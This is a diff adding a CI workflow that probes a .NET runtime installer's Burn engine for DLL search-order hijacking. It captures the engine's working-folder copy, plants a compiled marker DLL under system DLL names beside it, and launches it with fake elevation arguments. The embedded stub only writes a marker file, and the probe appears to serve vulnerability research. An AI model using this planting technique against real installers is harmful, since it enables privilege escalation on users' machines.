@@ -1,0 +1,97 @@
+name: H40 r5e Burn working-folder engine capture and dynamic-load probe (inert)
+run-name: H40 r5e Burn working-folder engine capture and dynamic-load probe (inert)
+
+# H40 round 5e, 2026-12-15. Inert; official .NET 11.0.1 runtime installer bundle.
+# Runs the bundle as the elevated runner account to capture the Burn working-folder
+# engine copy, then tests planted dynamic DLLs beside that copy.
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 25
+    steps:
+      - name: Setup bundle and stub
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Stop'
+          New-Item -ItemType Directory -Force -Path 'C:\h40burn','C:\h40burn\out' | Out-Null
+          $bundle = 'C:\h40burn\dotnet-runtime-11.0.1-win-x64.exe'
+          Invoke-WebRequest -Uri 'https://builds.dotnet.microsoft.com/dotnet/Runtime/11.0.1/dotnet-runtime-11.0.1-win-x64.exe' -OutFile $bundle -UseBasicParsing
+          $h = (Get-FileHash -Algorithm SHA256 $bundle).Hash
+          "H40R5E-BUNDLE sha256=$h"
+          if ($h -ne '5F007D8943C9D330FB229468A91E89AAE7E56842772056FD01D306E8D52E60E6') { throw 'bundle hash mismatch' }
+          $sig = Get-AuthenticodeSignature $bundle
+          "H40R5E-BUNDLE-SIGNATURE status=$($sig.Status) signer=$($sig.SignerCertificate.Subject)"
+          [IO.File]::WriteAllBytes('C:\h40burn\burn_stub.c', [Convert]::FromBase64String('I2luY2x1ZGUgPHdpbmRvd3MuaD4KQk9PTCBXSU5BUEkgRGxsTWFpbihISU5TVEFOQ0UgaGluc3QsIERXT1JEIHJlYXNvbiwgTFBWT0lEIHJlc2VydmVkKSB7CiAgICBpZiAocmVhc29uID09IERMTF9QUk9DRVNTX0FUVEFDSCkgewogICAgICAgIHdjaGFyX3QgbWFya2VyW01BWF9QQVRIXTsKICAgICAgICBEV09SRCBuID0gR2V0RW52aXJvbm1lbnRWYXJpYWJsZVcoTCJINDBfTUFSS0VSIiwgbWFya2VyLCBNQVhfUEFUSCk7CiAgICAgICAgaWYgKG4gPiAwICYmIG4gPCBNQVhfUEFUSCkgewogICAgICAgICAgICBIQU5ETEUgaCA9IENyZWF0ZUZpbGVXKG1hcmtlciwgRklMRV9BUFBFTkRfREFUQSwgRklMRV9TSEFSRV9SRUFEIHwgRklMRV9TSEFSRV9XUklURSwgTlVMTCwgT1BFTl9BTFdBWVMsIEZJTEVfQVRUUklCVVRFX05PUk1BTCwgTlVMTCk7CiAgICAgICAgICAgIGlmIChoICE9IElOVkFMSURfSEFORExFX1ZBTFVFKSB7CiAgICAgICAgICAgICAgICBEV09SRCB3OwogICAgICAgICAgICAgICAgV3JpdGVGaWxlKGgsICJINDAtQlVSTi1ETEwtTE9BREVEXHJcbiIsIDIwLCAmdywgTlVMTCk7CiAgICAgICAgICAgICAgICBDbG9zZUhhbmRsZShoKTsKICAgICAgICAgICAgfQogICAgICAgIH0KICAgIH0KICAgIHJldHVybiBUUlVFOwp9Cg=='))
+          $vswhere = Join-Path ${env:ProgramFiles(x86)} 'Microsoft Visual Studio\Installer\vswhere.exe'
+          $vs = & $vswhere -latest -products * -requires Microsoft.VisualStudio.Component.VC.Tools.x86.x64 -property installationPath
+          $vcvars = Join-Path $vs 'VC\Auxiliary\Build\vcvars64.bat'
+          $cmd = "call `"$vcvars`" >nul && cl /nologo /LD /MT /O1 `"C:\h40burn\burn_stub.c`" /Fe:`"C:\h40burn\burn_stub.dll`""
+          cmd /c $cmd
+          "H40R5E-STUB-SHA256=$((Get-FileHash -Algorithm SHA256 'C:\h40burn\burn_stub.dll').Hash)"
+          "H40R5E-SETUP-DONE"
+      - name: Run bundle as elevated runner and capture .be working folder
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          $roots = @('C:\Windows\Temp', $env:TEMP, 'C:\Users\h40burn\AppData\Local\Temp') | Where-Object { $_ -and (Test-Path $_) } | Sort-Object -Unique
+          Remove-Item 'C:\h40burn\engine' -Recurse -Force -ErrorAction SilentlyContinue
+          $p = Start-Process -FilePath 'C:\h40burn\dotnet-runtime-11.0.1-win-x64.exe' -ArgumentList @('/install','/passive','/norestart') -PassThru -NoNewWindow -RedirectStandardOutput 'C:\h40burn\out\bundle.out' -RedirectStandardError 'C:\h40burn\out\bundle.err' -WorkingDirectory 'C:\h40burn'
+          "H40R5E-PID=$($p.Id)"
+          $be = $null
+          for ($i = 0; $i -lt 120; $i++) {
+            foreach ($r in $roots) {
+              $be = Get-ChildItem $r -Recurse -Directory -Filter '.be' -ErrorAction SilentlyContinue | Select-Object -First 1
+              if ($be) { break }
+            }
+            if ($be) { break }
+            if ($p.HasExited) { break }
+            Start-Sleep -Milliseconds 500
+          }
+          if ($be) {
+            "H40R5E-BE=$($be.FullName)"
+            Get-ChildItem $be.FullName -Recurse -File | ForEach-Object { "H40R5E-BE-FILE=$($_.FullName) size=$($_.Length)" }
+            New-Item -ItemType Directory -Force -Path 'C:\h40burn\engine' | Out-Null
+            Copy-Item (Join-Path $be.FullName '*') 'C:\h40burn\engine' -Recurse -Force -ErrorAction SilentlyContinue
+            "H40R5E-ENGINE-FILES:"
+            Get-ChildItem 'C:\h40burn\engine' -Recurse -File | ForEach-Object { "H40R5E-ENGINE=$($_.FullName) size=$($_.Length) sha256=$((Get-FileHash -Algorithm SHA256 $_.FullName).Hash)" }
+          } else {
+            "H40R5E-BE=NONE exited=$($p.HasExited) exitcode=$(if ($p.HasExited) { $p.ExitCode } else { 'running' })"
+            "H40R5E-ROOTS=$($roots -join ';')"
+          }
+          try { if (-not $p.HasExited) { $p.Kill() } } catch {}
+          Get-Process 'dotnet-runtime-11.0.1-win-x64' -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          'H40R5E-CAPTURE-END'
+      - name: Test planted dynamic DLLs beside working-folder engine copy
+        shell: pwsh
+        run: |
+          $ErrorActionPreference = 'Continue'
+          if (-not (Test-Path 'C:\h40burn\engine')) { 'H40R5E-DYN-NO-ENGINE'; exit 0 }
+          $engineExe = Get-ChildItem 'C:\h40burn\engine' -Filter '*.exe' -File -ErrorAction SilentlyContinue | Select-Object -First 1
+          if (-not $engineExe) { 'H40R5E-DYN-NO-EXE'; exit 0 }
+          "H40R5E-DYN-ENGINE=$($engineExe.FullName) size=$($engineExe.Length) sha256=$((Get-FileHash -Algorithm SHA256 $engineExe.FullName).Hash)"
+          $ascii = [Text.Encoding]::ASCII.GetString([IO.File]::ReadAllBytes($engineExe.FullName))
+          foreach ($s in @('msi.dll','version.dll','cabinet.dll','wininet.dll','crypt32.dll','feclient.dll','msasn1.dll','clbcatq.dll','AvoidLocalDllRedirection','AppInitialize','SafelyLoad')) {
+            "H40R5E-DYN-STRING $s=$($ascii.Contains($s))"
+          }
+          foreach ($name in @('msi.dll','version.dll','cabinet.dll','wininet.dll','crypt32.dll','feclient.dll')) {
+            $dir = Join-Path 'C:\h40burn' ('dyn-' + ($name -replace '[^A-Za-z0-9]','_'))
+            if (Test-Path $dir) { Remove-Item $dir -Recurse -Force -ErrorAction SilentlyContinue }
+            Copy-Item 'C:\h40burn\engine' $dir -Recurse -Force
+            Copy-Item 'C:\h40burn\burn_stub.dll' (Join-Path $dir $name) -Force
+            $mark = Join-Path 'C:\h40burn' ('marker-' + ($name -replace '[^A-Za-z0-9]','_') + '.txt')
+            if (Test-Path $mark) { Remove-Item $mark -Force -ErrorAction SilentlyContinue }
+            $env:H40_MARKER = $mark
+            $o = Join-Path 'C:\h40burn' ('dyn-' + $name + '.out'); $e = Join-Path 'C:\h40burn' ('dyn-' + $name + '.err')
+            $proc = Start-Process -FilePath (Get-ChildItem $dir -Filter '*.exe' -File | Select-Object -First 1).FullName -ArgumentList @('-q','-burn.elevated','00000000-0000-0000-0000-000000000000','00000000','4242') -PassThru -NoNewWindow -RedirectStandardOutput $o -RedirectStandardError $e -WorkingDirectory $dir
+            if (-not $proc.WaitForExit(8000)) { $proc.Kill(); "H40R5E-DYN $name TIMEOUT" } else { "H40R5E-DYN $name exit=$($proc.ExitCode)" }
+            $mc = if (Test-Path $mark) { (Get-Content $mark -Raw) -replace "`r?`n",' | ' } else { 'NONE' }
+            "H40R5E-DYN $name marker=[$mc] stderr=[$((Get-Content $e -Raw -ErrorAction SilentlyContinue) -replace "`r?`n",' ')]"
+          }
+          'H40R5E-DYN-END'
